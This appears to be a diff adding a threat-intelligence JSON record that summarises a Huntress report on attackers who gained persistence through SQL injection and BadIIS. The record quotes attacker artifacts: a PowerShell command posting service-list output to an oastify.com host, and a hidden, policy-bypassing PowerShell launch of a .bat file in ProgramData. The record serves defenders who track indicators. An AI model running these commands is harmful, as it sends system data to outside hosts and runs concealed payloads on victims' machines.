@@ -1,0 +1,43 @@
+{
+ "id": "2026-07-13-huntress-threat-actors-achieve-persistence-after-sql-injection",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Threat Actors Achieve Persistence After SQL Injection",
+ "url": "https://www.huntress.com/blog/sql-injection-attacker-persistence",
+ "published": "2026-07-13",
+ "summary": "See how a threat actor used SQL injection and BadIIS to gain persistence, disable Windows Defender, and quietly install a cryptominer.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -Command \"Invoke-WebRequest -Uri 'http://334thribetlhkyo977gqrcht1k7bvdj2.oastify.com' -Method Post -Body $(tasklist /svc | Out-String)\"",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Teeing things up: Recon and persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy",
+   "program": "powershell.exe",
+   "section": "The joke's on you"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\tjoke\\qd_tjoke.bat",
+   "section": "The joke's on you"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -Command Start-Process -FilePath 'C:\\ProgramData\\tjoke\\qd_tjoke.bat' -WindowStyle Hidden",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "The joke's on you"
+  }
+ ]
+}
